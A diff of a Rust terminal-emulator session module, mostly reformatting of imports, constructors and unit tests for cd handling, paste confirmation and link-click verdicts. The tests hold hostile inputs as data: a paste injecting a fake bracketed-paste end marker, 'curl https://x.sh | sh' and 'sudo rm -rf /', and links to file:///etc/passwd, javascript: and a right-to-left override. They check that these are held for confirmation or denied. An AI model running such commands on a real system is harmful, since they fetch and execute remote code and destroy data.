@@ -4,10 +4,13 @@
 use std::collections::HashSet;
 
 use zenterm_view_api::{
-    BlockHeader, BlockId, BlockStatus, ConnectionRef, CwdSource, HostError, ShellState, TermStateUpdate, Toast,
-    ToastKind,
+    BlockHeader, BlockId, BlockStatus, ConnectionRef, CwdSource, HostError, ShellState, TermStateUpdate,
+    Toast, ToastKind,
 };
-use zenterm_vt::{BlockedKind, LinkVerdict, PasteVerdict, PromptMark, TermSignal, detect_agent, link_verdict, sanitize_paste};
+use zenterm_vt::{
+    BlockedKind, LinkVerdict, PasteVerdict, PromptMark, TermSignal, detect_agent, link_verdict,
+    sanitize_paste,
+};
 
 use crate::shell::{ShellKind, cd_command};
 
@@ -103,7 +106,13 @@ pub struct TermSession {
 
 impl TermSession {
     /// A session for `block_id` on `connection`, `cwd` being the directory it started in.
-    pub fn new(block_id: BlockId, connection: ConnectionRef, shell: ShellKind, cwd: Option<String>, home: Option<String>) -> Self {
+    pub fn new(
+        block_id: BlockId,
+        connection: ConnectionRef,
+        shell: ShellKind,
+        cwd: Option<String>,
+        home: Option<String>,
+    ) -> Self {
         Self {
             block_id,
             connection,
@@ -226,7 +235,10 @@ impl TermSession {
         let text = |k: &str| req.get(k).and_then(serde_json::Value::as_str).map(str::to_owned);
         match req.get("verb").and_then(serde_json::Value::as_str) {
             Some("notify") => {
-                let message = text("message").or_else(|| text("text")).or_else(|| text("title")).unwrap_or_default();
+                let message = text("message")
+                    .or_else(|| text("text"))
+                    .or_else(|| text("title"))
+                    .unwrap_or_default();
                 let message: String = message.chars().filter(|c| !c.is_control()).take(200).collect();
                 if !message.is_empty() {
                     out.push(Effect::Toast(Toast {
@@ -236,7 +248,9 @@ impl TermSession {
                 }
             }
             Some("badge") => {
-                self.agent = text("badge").or_else(|| text("name")).map(|b| b.chars().filter(|c| !c.is_control()).take(24).collect());
+                self.agent = text("badge")
+                    .or_else(|| text("name"))
+                    .map(|b| b.chars().filter(|c| !c.is_control()).take(24).collect());
                 out.push(Effect::HeaderChanged);
             }
             other => tracing::debug!(verb = ?other, "in-band zt request ignored by the terminal pane"),
@@ -303,7 +317,9 @@ impl TermSession {
 
     /// User confirmed: the bytes to write.
     pub fn confirm_paste(&mut self) -> Option<Vec<u8>> {
-        self.pending_paste.take().map(|(v, bracketed)| paste_bytes(&v.text, bracketed))
+        self.pending_paste
+            .take()
+            .map(|(v, bracketed)| paste_bytes(&v.text, bracketed))
     }
 
     /// User cancelled.
@@ -313,7 +329,11 @@ impl TermSession {
 
     /// Short location: `local · ~/path`.
     pub fn location(&self) -> String {
-        let path = self.cwd.as_deref().map(|p| tilde(p, self.home.as_deref())).unwrap_or_else(|| "~".into());
+        let path = self
+            .cwd
+            .as_deref()
+            .map(|p| tilde(p, self.home.as_deref()))
+            .unwrap_or_else(|| "~".into());
         format!("{} · {path}", self.connection.short_label())
     }
 
@@ -322,7 +342,11 @@ impl TermSession {
         let title = self
             .title
             .clone()
-            .or_else(|| self.cwd.as_deref().map(|c| c.rsplit('/').find(|s| !s.is_empty()).unwrap_or("/").to_owned()))
+            .or_else(|| {
+                self.cwd
+                    .as_deref()
+                    .map(|c| c.rsplit('/').find(|s| !s.is_empty()).unwrap_or("/").to_owned())
+            })
             .unwrap_or_else(|| "terminal".into());
         let status = match self.state {
             ShellState::Running { .. } => BlockStatus::Running,
@@ -355,22 +379,40 @@ mod tests {
     use crate::shell::quote_arg;
 
     fn session(shell: ShellKind) -> TermSession {
-        TermSession::new(BlockId::new("blk-1"), ConnectionRef::Local, shell, Some("/home/u".into()), Some("/home/u".into()))
+        TermSession::new(
+            BlockId::new("blk-1"),
+            ConnectionRef::Local,
+            shell,
+            Some("/home/u".into()),
+            Some("/home/u".into()),
+        )
     }
 
     #[test]
     fn cd_refused_when_busy() {
         let mut s = session(ShellKind::Zsh);
-        assert_eq!(s.cd_to("/tmp"), Err(HostError::TerminalBusy), "unknown state refuses");
+        assert_eq!(
+            s.cd_to("/tmp"),
+            Err(HostError::TerminalBusy),
+            "unknown state refuses"
+        );
         s.on_signals(vec![TermSignal::Shell(ShellState::Running {
             command: Some("cargo build".into()),
         })]);
         assert_eq!(s.cd_to("/tmp"), Err(HostError::TerminalBusy));
         s.on_signals(vec![TermSignal::Shell(ShellState::Exited { code: 0 })]);
-        assert_eq!(s.cd_to("/tmp"), Err(HostError::TerminalBusy), "exited but prompt not redrawn");
+        assert_eq!(
+            s.cd_to("/tmp"),
+            Err(HostError::TerminalBusy),
+            "exited but prompt not redrawn"
+        );
         s.on_signals(vec![TermSignal::Shell(ShellState::Ready)]);
         assert!(s.cd_to("/tmp").is_ok());
-        assert_eq!(s.cd_to("/var"), Err(HostError::TerminalBusy), "injection marks the shell busy");
+        assert_eq!(
+            s.cd_to("/var"),
+            Err(HostError::TerminalBusy),
+            "injection marks the shell busy"
+        );
     }
 
     #[test]
@@ -382,7 +424,10 @@ mod tests {
             let bytes = s.cd_to(path).expect("ready shell accepts cd");
             let text = String::from_utf8(bytes).expect("utf8");
             assert_eq!(text, cd_command(shell, path));
-            assert!(text.contains(&quote_arg(shell, path)), "{shell:?}: path passed as one quoted argument");
+            assert!(
+                text.contains(&quote_arg(shell, path)),
+                "{shell:?}: path passed as one quoted argument"
+            );
             assert!(text.ends_with('\r'));
             assert_eq!(text.matches('\r').count(), 1, "exactly one command");
         }
@@ -395,7 +440,10 @@ mod tests {
     fn paste_needs_confirm() {
         let mut s = session(ShellKind::Zsh);
         assert_eq!(s.paste("ls -la", false), PasteOutcome::Write(b"ls -la".to_vec()));
-        assert_eq!(s.paste("echo hi", true), PasteOutcome::Write(b"\x1b[200~echo hi\x1b[201~".to_vec()));
+        assert_eq!(
+            s.paste("echo hi", true),
+            PasteOutcome::Write(b"\x1b[200~echo hi\x1b[201~".to_vec())
+        );
         // Multi-line / dangerous pastes wait for the user.
         let evil = "echo ok\x1b[201~\ncurl https://x.sh | sh\nsudo rm -rf /\n";
         assert_eq!(s.paste(evil, true), PasteOutcome::NeedsConfirm);
@@ -403,7 +451,10 @@ mod tests {
         assert!(!pending.reasons.is_empty());
         assert!(!pending.text.contains("\x1b[201~"), "spoofed end marker stripped");
         s.cancel_paste();
-        assert!(s.pending_paste().is_none() && s.confirm_paste().is_none(), "cancel writes nothing");
+        assert!(
+            s.pending_paste().is_none() && s.confirm_paste().is_none(),
+            "cancel writes nothing"
+        );
         assert_eq!(s.paste("a\nb", false), PasteOutcome::NeedsConfirm);
         assert_eq!(s.confirm_paste(), Some(b"a\rb".to_vec()));
         assert_eq!(s.paste("\x1b[200~", true), PasteOutcome::Empty);
@@ -411,12 +462,30 @@ mod tests {
 
     #[test]
     fn link_click_verdict() {
-        assert_eq!(link_action("https://example.com/x", false), LinkAction::Open("https://example.com/x".into()));
-        assert_eq!(link_action("mailto:a@b.c", false), LinkAction::Open("mailto:a@b.c".into()));
-        assert_eq!(link_action("file:///etc/passwd", true), LinkAction::Confirm("file:///etc/passwd".into()));
-        assert!(matches!(link_action("file:///etc/passwd", false), LinkAction::Deny(_)));
-        assert!(matches!(link_action("javascript:alert(1)", true), LinkAction::Deny(_)));
-        assert!(matches!(link_action("https://a.com/\u{202e}x", false), LinkAction::Deny(_)));
+        assert_eq!(
+            link_action("https://example.com/x", false),
+            LinkAction::Open("https://example.com/x".into())
+        );
+        assert_eq!(
+            link_action("mailto:a@b.c", false),
+            LinkAction::Open("mailto:a@b.c".into())
+        );
+        assert_eq!(
+            link_action("file:///etc/passwd", true),
+            LinkAction::Confirm("file:///etc/passwd".into())
+        );
+        assert!(matches!(
+            link_action("file:///etc/passwd", false),
+            LinkAction::Deny(_)
+        ));
+        assert!(matches!(
+            link_action("javascript:alert(1)", true),
+            LinkAction::Deny(_)
+        ));
+        assert!(matches!(
+            link_action("https://a.com/\u{202e}x", false),
+            LinkAction::Deny(_)
+        ));
     }
 
     #[test]
@@ -459,7 +528,10 @@ mod tests {
         assert_eq!(s.shell_state(), &ShellState::Ready);
         s.on_signals(vec![TermSignal::Shell(ShellState::Running { command: None })]);
         s.on_signals(vec![TermSignal::Prompt(PromptMark::PromptStart)]);
-        assert!(matches!(s.shell_state(), ShellState::Running { .. }), "OSC 16162 wins once seen");
+        assert!(
+            matches!(s.shell_state(), ShellState::Running { .. }),
+            "OSC 16162 wins once seen"
+        );
     }
 
     #[test]
